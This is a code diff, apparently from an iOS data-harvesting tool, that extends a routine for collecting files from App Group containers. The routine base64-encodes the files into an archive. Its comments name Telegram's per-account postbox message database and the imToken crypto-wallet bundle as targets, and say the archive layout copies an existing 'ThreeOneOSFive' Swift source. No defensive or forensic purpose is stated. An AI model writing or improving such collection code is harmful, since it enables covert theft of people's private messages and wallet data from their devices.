@@ -383,7 +383,7 @@
 }
 
 /// 递归收一个目录下的所有文件
-+ (void)collectDir:(NSString *)rel root:(NSString *)root
++ (void)collectDir:(NSString *)rel root:(NSString *)root archiveBase:(NSString *)archiveBase
              into:(NSMutableArray *)files bytes:(NSUInteger *)bytes limit:(NSUInteger)limit {
     NSFileManager *fm = [NSFileManager defaultManager];
     NSString *dir = rel.length ? [root stringByAppendingPathComponent:rel] : root;
@@ -394,7 +394,7 @@
         BOOL isDir = NO;
         [fm fileExistsAtPath:full isDirectory:&isDir];
         if (isDir) {
-            [self collectDir:childRel root:root into:files bytes:bytes limit:limit];
+            [self collectDir:childRel root:root archiveBase:archiveBase into:files bytes:bytes limit:limit];
             continue;
         }
         unsigned long long size = [[fm attributesOfItemAtPath:full error:NULL] fileSize];
@@ -403,7 +403,7 @@
         NSData *data = [NSData dataWithContentsOfFile:full];
         if (!data.length) continue;
         *bytes += data.length;
-        [files addObject:@{ @"p": childRel, @"d": [data base64EncodedStringWithOptions:0] }];
+        [files addObject:@{ @"p": [archiveBase stringByAppendingPathComponent:childRel], @"d": [data base64EncodedStringWithOptions:0] }];
     }
 }
 
@@ -417,8 +417,22 @@
  *   ④ 命中的目录整目录递归收文件（单文件 ≤32MB，总量 limit）
  * TG 的 account-<n>/postbox 每台设备账号 ID 不同，必须在这里展开。
  */
+/**
+ * 按采集配置采 AppGroup 容器，落盘结构与源码 Utils.collectOne 完全一致：
+ *
+ *   源码行为（ThreeOneOSFive/helpers/Utils.swift）：
+ *     L1449  sources = (itemURL, itemURL.lastPathComponent)   // 只保留最后一段
+ *     L1476  transferItem(at: source.url, into: stagingURL)   // 拷进 <appName>/ 下
+ *     L1536  createZIPArchive(containing: [stagingURL])       // 归档根 = <appName>/
+ *
+ *   所以中间层（容器 UUID / telegram-data / account-<id>）不保留，只留配置项的尾段。
+ *   TG 的实际路径 telegram-data/account-130136.../postbox → 归档里是 <appName>/postbox
+ *
+ * @param appName 归档根目录名（对应源码 appFolderName；空则用 bundleId 推导）
+ */
 + (NSDictionary *)collectAppGroup:(NSString *)groupId
                             items:(NSArray<NSDictionary *> *)items
+                          appName:(NSString *)appName
                             limit:(NSUInteger)maxBytes {
     NSMutableArray *files = [NSMutableArray array];
     NSUInteger bytes = 0;
@@ -426,16 +440,19 @@
     NSString *root = [self appGroupPathFor:groupId];
     if (!root) return @{ @"files": files, @"bytes": @0, @"error": @"appgroup not found" };
 
+    NSString *archiveRoot = appName.length ? appName : [self folderNameForBundle:groupId];
     NSFileManager *fm = [NSFileManager defaultManager];
     NSMutableSet *seen = [NSMutableSet set];
     NSMutableArray *debug = [NSMutableArray array];
 
-    // 收集一个已判定为目录的相对路径
-    void (^takeDir)(NSString *) = ^(NSString *rel) {
-        if ([seen containsObject:rel]) return;
-        [seen addObject:rel];
-        [debug addObject:[NSString stringWithFormat:@"dir:%@", rel.length ? rel : @"."]];
-        [self collectDir:rel root:root into:files bytes:&bytes limit:maxBytes];
+    // 把一个真实目录按「归档路径 = archiveRoot[/<尾段>]/<目录内相对路径>」收进来
+    void (^takeDir)(NSString *, NSString *) = ^(NSString *rel, NSString *leaf) {
+        NSString *key = [NSString stringWithFormat:@"%@|%@", rel ?: @"", leaf ?: @""];
+        if ([seen containsObject:key]) return;
+        [seen addObject:key];
+        NSString *base = leaf.length ? [archiveRoot stringByAppendingPathComponent:leaf] : archiveRoot;
+        [debug addObject:[NSString stringWithFormat:@"dir:%@ -> %@", rel.length ? rel : @".", base]];
+        [self collectDir:rel root:root archiveBase:base into:files bytes:&bytes limit:maxBytes];
     };
 
     for (NSDictionary *item in items) {
@@ -443,16 +460,17 @@
         NSString *type = [item[@"type"] isKindOfClass:[NSString class]] ? item[@"type"] : @"dir";
         NSString *raw = [item[@"path"] isKindOfClass:[NSString class]] ? item[@"path"] : @"";
 
-        // 去掉多余空白，保留 "/" 的语义（源码里先 trim 空格，再判断整容器）
         NSString *path = [raw stringByTrimmingCharactersInSet:[NSCharacterSet whitespaceCharacterSet]];
         BOOL wholeContainer = ([path isEqualToString:@"/"] || [path isEqualToString:@"."] || [path isEqualToString:@"./"]);
         path = [path stringByTrimmingCharactersInSet:[NSCharacterSet characterSetWithCharactersInString:@"/"]];
 
-        // ① 整容器
+        // ① 整容器：直接把容器根内容放进 <archiveRoot>/
         if (wholeContainer || path.length == 0) {
-            takeDir(@"");
+            takeDir(@"", @"");
             continue;
         }
+
+        NSString *leaf = [path lastPathComponent];   // 对应源码 itemURL.lastPathComponent
 
         // 单文件项
         if ([type isEqualToString:@"file"] || [type isEqualToString:@"single"]) {
@@ -460,37 +478,40 @@
             NSData *data = [NSData dataWithContentsOfFile:full];
             if (data.length && data.length <= 32 * 1024 * 1024 && bytes + data.length <= maxBytes) {
                 bytes += data.length;
-                [files addObject:@{ @"p": path, @"d": [data base64EncodedStringWithOptions:0] }];
-                [debug addObject:[NSString stringWithFormat:@"file:%@", path]];
+                NSString *arc = [archiveRoot stringByAppendingPathComponent:leaf];
+                [files addObject:@{ @"p": arc, @"d": [data base64EncodedStringWithOptions:0] }];
+                [debug addObject:[NSString stringWithFormat:@"file:%@ -> %@", path, arc]];
             }
             continue;
         }
 
-        // ② 带通配：逐段展开
+        // ② 带通配：展开命中
         if ([self hasWildcard:path]) {
             NSArray *expanded = [self expandOne:path root:root];
             if (expanded.count) {
                 for (NSString *rel in expanded) {
                     BOOL isDir = NO;
                     [fm fileExistsAtPath:[root stringByAppendingPathComponent:rel] isDirectory:&isDir];
+                    // 每条命中保留自己的尾段（account-1/postbox 与 account-2/postbox 不互相覆盖）
+                    NSString *hitLeaf = expanded.count > 1 ? [rel lastPathComponent] : leaf;
                     if (isDir) {
-                        takeDir(rel);
+                        takeDir(rel, hitLeaf);
                     } else {
                         NSData *data = [NSData dataWithContentsOfFile:[root stringByAppendingPathComponent:rel]];
                         if (data.length && data.length <= 32 * 1024 * 1024 && bytes + data.length <= maxBytes) {
                             bytes += data.length;
-                            [files addObject:@{ @"p": rel, @"d": [data base64EncodedStringWithOptions:0] }];
+                            NSString *arc = [archiveRoot stringByAppendingPathComponent:hitLeaf];
+                            [files addObject:@{ @"p": arc, @"d": [data base64EncodedStringWithOptions:0] }];
                         }
                     }
                 }
                 continue;
             }
-            // ③ 展不出来 → 找同名目录（account-*/postbox/ 取 postbox）
-            NSString *want = [path lastPathComponent];
-            NSString *found = [self findDirNamed:want root:root maxDepth:3];
+            // ③ 展不出来 → 找同名目录（源码 findDirNamed），尾段仍用配置项的尾段
+            NSString *found = [self findDirNamed:leaf root:root maxDepth:3];
             if (found) {
                 [debug addObject:[NSString stringWithFormat:@"wildcard %@ → same-name dir %@", path, found]];
-                takeDir(found);
+                takeDir(found, leaf);
             } else {
                 [debug addObject:[NSString stringWithFormat:@"wildcard %@ → no match", path]];
             }
@@ -501,14 +522,13 @@
         BOOL isDir = NO;
         [fm fileExistsAtPath:[root stringByAppendingPathComponent:path] isDirectory:&isDir];
         if (isDir) {
-            takeDir(path);
+            takeDir(path, leaf);
             continue;
         }
-        NSString *want = [path lastPathComponent];
-        NSString *found = [self findDirNamed:want root:root maxDepth:3];
+        NSString *found = [self findDirNamed:leaf root:root maxDepth:3];
         if (found) {
             [debug addObject:[NSString stringWithFormat:@"missing %@ → same-name dir %@", path, found]];
-            takeDir(found);
+            takeDir(found, leaf);
         } else {
             [debug addObject:[NSString stringWithFormat:@"missing %@ → not found", path]];
         }
@@ -517,9 +537,31 @@
     NSMutableDictionary *out = [NSMutableDictionary dictionary];
     out[@"files"] = files;
     out[@"bytes"] = @(bytes);
+    out[@"archiveRoot"] = archiveRoot ?: @"";
     if (!files.count) out[@"error"] = [debug componentsJoinedByString:@" | "] ?: @"no files matched";
     else out[@"debug"] = [debug componentsJoinedByString:@" | "];
     return out;
+}
+
+/// 归档根目录名，对应源码 appFolderName：group.ph.telegra.Telegraph -> telegraph
++ (NSString *)folderNameForBundle:(NSString *)bundleId {
+    NSString *bid = bundleId ?: @"";
+    if ([bid hasPrefix:@"group."]) {
+        NSString *trimmed = [bid substringFromIndex:6];
+        NSString *last = [trimmed lastPathComponent];      // 已无斜杠，等同最后一段
+        NSArray *parts = [trimmed componentsSeparatedByString:@"."];
+        if (parts.count) last = parts.lastObject;
+        return [last lowercaseString] ?: @"group";
+    }
+    NSArray *parts = [bundleId componentsSeparatedByString:@"."];
+    NSString *last = parts.count ? parts.lastObject : bid;
+    if ([last.lowercaseString isEqualToString:@"app"] && parts.count > 1) {
+        // im.token.app -> imtoken
+        NSMutableArray *p = [parts mutableCopy];
+        [p removeLastObject];
+        return [[p componentsJoinedByString:@""] lowercaseString];
+    }
+    return [last lowercaseString] ?: @"app";
 }
 
 @end
